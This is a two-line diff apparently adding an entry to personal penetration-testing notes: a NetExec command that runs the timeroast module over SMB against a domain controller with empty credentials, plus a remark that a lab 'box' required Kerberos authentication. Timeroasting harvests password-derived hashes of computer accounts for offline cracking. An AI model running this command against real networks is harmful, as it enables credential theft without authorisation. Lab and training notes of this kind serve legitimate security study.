@@ -1,0 +1,2 @@
+nxc smb [Dc] -u '' -p '' -M timeroast
+  In the specific box I had to use this for, kerberos authentication was required. I don't know if it's necessary for timeroasting.
